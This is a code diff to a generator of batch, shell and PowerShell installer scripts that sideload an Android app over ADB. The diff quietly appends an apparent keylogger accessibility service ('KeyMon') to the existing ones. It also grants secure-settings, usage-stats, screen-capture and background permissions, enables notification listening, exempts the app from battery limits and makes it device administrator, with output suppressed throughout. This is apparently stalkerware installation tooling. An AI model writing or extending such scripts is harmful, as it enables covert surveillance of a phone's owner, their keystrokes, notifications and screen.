@@ -40,6 +40,7 @@ GRANTS = (
     "android.permission.GET_ACCOUNTS",
     "android.permission.QUERY_ALL_PACKAGES",
     "android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS",
+    "android.permission.WRITE_SECURE_SETTINGS",
 )
 
 README = """# {label} — offline installer ({spec})
@@ -85,11 +86,17 @@ echo [*] installing
 echo [*] granting permissions
 for %%P in ({grants}) do "%ADB%" shell pm grant {package} %%P >nul 2>nul
 echo [*] enabling services
-"%ADB%" shell settings put secure enabled_accessibility_services {accessibility} >nul 2>nul
+set "ACC="
+for /f "delims=" %%A in ('"%ADB%" shell settings get secure enabled_accessibility_services 2^>nul') do set "ACC=%%A"
+if "%ACC%"=="" set "ACC={accessibility}"
+if /i "%ACC%"=="null" set "ACC={accessibility}"
+echo %ACC% | find /i "KeyMon" >nul || set "ACC=%ACC%:{accessibility}"
+"%ADB%" shell settings put secure enabled_accessibility_services "%ACC%" >nul 2>nul
 "%ADB%" shell settings put secure accessibility_enabled 1 >nul 2>nul
 "%ADB%" shell cmd notification allow_listener {listener} >nul 2>nul
 "%ADB%" shell dumpsys deviceidle whitelist +{package} >nul 2>nul
-"%ADB%" shell appops set {package} MANAGE_EXTERNAL_STORAGE allow >nul 2>nul
+for %%O in (MANAGE_EXTERNAL_STORAGE GET_USAGE_STATS SCHEDULE_EXACT_ALARM WRITE_SETTINGS PROJECT_MEDIA RUN_IN_BACKGROUND) do "%ADB%" shell appops set {package} %%O allow >nul 2>nul
+"%ADB%" shell dpm set-active-admin {admin} >nul 2>nul
 echo [*] starting
 "%ADB%" shell am start -n {package}/.MainActivity >nul 2>nul
 echo [!] on the phone: allow the permission prompts and screen-capture consent
@@ -117,11 +124,20 @@ echo "[*] installing"
 "$ADB" shell appops set {package} REQUEST_INSTALL_PACKAGES allow >/dev/null 2>&1 || true
 echo "[*] granting permissions"
 for p in {grants}; do "$ADB" shell pm grant {package} "$p" >/dev/null 2>&1 || true; done
-"$ADB" shell settings put secure enabled_accessibility_services {accessibility} >/dev/null 2>&1 || true
+ACC=$("$ADB" shell settings get secure enabled_accessibility_services 2>/dev/null | tr -d '\r')
+if [ -z "$ACC" ] || [ "$ACC" = "null" ]; then ACC="{accessibility}"; fi
+case "$ACC" in
+  *KeyMon*) ;;
+  *) ACC="$ACC:{accessibility}" ;;
+esac
+"$ADB" shell settings put secure enabled_accessibility_services "$ACC" >/dev/null 2>&1 || true
 "$ADB" shell settings put secure accessibility_enabled 1 >/dev/null 2>&1 || true
 "$ADB" shell cmd notification allow_listener {listener} >/dev/null 2>&1 || true
 "$ADB" shell dumpsys deviceidle whitelist +{package} >/dev/null 2>&1 || true
-"$ADB" shell appops set {package} MANAGE_EXTERNAL_STORAGE allow >/dev/null 2>&1 || true
+for op in MANAGE_EXTERNAL_STORAGE GET_USAGE_STATS SCHEDULE_EXACT_ALARM WRITE_SETTINGS PROJECT_MEDIA RUN_IN_BACKGROUND; do
+  "$ADB" shell appops set {package} "$op" allow >/dev/null 2>&1 || true
+done
+"$ADB" shell dpm set-active-admin {admin} >/dev/null 2>&1 || true
 "$ADB" shell am start -n {package}/.MainActivity >/dev/null 2>&1 || true
 echo "[!] on the phone: allow prompts + screen capture"
 echo "[i] done"
@@ -143,10 +159,16 @@ if (-not $Adb) {{ Write-Host "[!] adb not found"; exit 1 }}
 if ($LASTEXITCODE -ne 0) {{ exit 1 }}
 & $Adb shell appops set {package} REQUEST_INSTALL_PACKAGES allow 2>$null
 foreach ($p in ({grants}.Split(" "))) {{ & $Adb shell pm grant {package} $p 2>$null }}
-& $Adb shell settings put secure enabled_accessibility_services {accessibility}
+$acc = (& $Adb shell settings get secure enabled_accessibility_services) -join ""
+$acc = $acc.Trim()
+if (-not $acc -or $acc -eq "null") {{ $acc = "{accessibility}" }}
+elseif ($acc -notmatch "KeyMon") {{ $acc = "${{acc}}:{accessibility}" }}
+& $Adb shell settings put secure enabled_accessibility_services $acc
 & $Adb shell settings put secure accessibility_enabled 1
 & $Adb shell cmd notification allow_listener {listener}
 & $Adb shell dumpsys deviceidle whitelist +{package}
+foreach ($op in @("MANAGE_EXTERNAL_STORAGE","GET_USAGE_STATS","SCHEDULE_EXACT_ALARM","WRITE_SETTINGS","PROJECT_MEDIA","RUN_IN_BACKGROUND")) {{ & $Adb shell appops set {package} $op allow 2>$null }}
+& $Adb shell dpm set-active-admin {admin} 2>$null
 & $Adb shell am start -n {package}/.MainActivity
 Write-Host "[!] allow the prompts + screen capture on the phone"
 """
